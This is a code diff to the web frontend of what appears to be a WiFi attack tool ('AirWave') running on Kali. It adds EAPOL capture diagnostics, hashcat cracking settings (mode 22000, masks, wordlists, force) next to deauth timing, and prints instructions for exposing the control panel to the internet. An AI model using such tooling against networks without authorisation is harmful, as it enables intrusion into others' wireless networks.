+          ${rows.length ? `
+            <div style="color:var(--text);font-weight:500;margin:14px 0 6px">抓包诊断</div>
+            <table style="width:100%;font-size:13px;border-collapse:collapse">
+              ${rows.map(([k,v]) => `<tr><td style="color:var(--text2);padding:3px 0">${k}</td><td style="text-align:right;font-family:monospace">${v}</td></tr>`).join('')}
+            </table>` : ''}
+          ${missing.length ? `
+            <div style="color:var(--text);font-weight:500;margin:14px 0 6px">EAPOL 还缺什么</div>
+            ${missing.map(li).join('')}` : ''}
+          ${advice.length ? `
+            <div style="color:var(--text);font-weight:500;margin:14px 0 6px">下一步</div>
+            ${advice.map(li).join('')}` : ''}
         </div>`;
     }
   }
@@ -2019,7 +2979,7 @@ async function crackAsset(filename) {
   await fetch('/api/attack/from_asset', {
     method: 'POST',
     headers: {'Content-Type': 'application/json'},
-    body: JSON.stringify({filename: filename})
+    body: JSON.stringify(Object.assign({filename: filename}, collectAttackParams()))
   });
   // 跳转到攻击页面
   document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
@@ -2035,6 +2995,11 @@ async function crackAsset(filename) {
 }
 
 // ---- 配置 ----
+function applyMaskPreset() {
+  const sel = document.getElementById('cfg-mask-preset');
+  if (sel.value) document.getElementById('cfg-mask').value = sel.value;
+}
+
 async function loadConfig() {
   const r = await fetch('/api/config');
   const c = await r.json();
@@ -2051,6 +3016,10 @@ async function loadConfig() {
   document.getElementById('cfg-wait').value = c.deauth_wait || 18;
   document.getElementById('cfg-mode').value = c.hashcat_mode || '22000';
   document.getElementById('cfg-mask').value = c.hashcat_mask || '';
+  document.getElementById('cfg-workload').value = c.hashcat_workload || 2;
+  document.getElementById('cfg-device').value = (c.hashcat_device === 0 ? 0 : (c.hashcat_device || 2));
+  document.getElementById('cfg-wordlist').value = c.wordlist_dir || '';
+  document.getElementById('cfg-force').checked = c.hashcat_force !== false;
 }
 
 async function saveConfig() {
@@ -2068,6 +3037,10 @@ async function saveConfig() {
     deauth_wait: parseInt(document.getElementById('cfg-wait').value) || 18,
     hashcat_mode: document.getElementById('cfg-mode').value,
     hashcat_mask: document.getElementById('cfg-mask').value,
+    hashcat_workload: parseInt(document.getElementById('cfg-workload').value) || 2,
+    hashcat_device: parseInt(document.getElementById('cfg-device').value) || 2,
+    hashcat_force: document.getElementById('cfg-force').checked,
+    wordlist_dir: document.getElementById('cfg-wordlist').value,
   };
   await fetch('/api/config', {
     method: 'POST',
@@ -2157,9 +3130,10 @@ loadConfig();
 if __name__ == "__main__":
     import uvicorn
     print("=" * 55)
-    print("  WiFi 测试工具已启动")
+    print("  AirWave v0.2.3 已启动")
     print("  Kali 本地:  http://127.0.0.1:8000")
     print("  局域网访问: http://<Kali-IP>:8000")
     print("  公网访问:   路由器映射 8000 端口 -> Kali")
     print("=" * 55)
     uvicorn.run(app, host="0.0.0.0", port=8000)
+
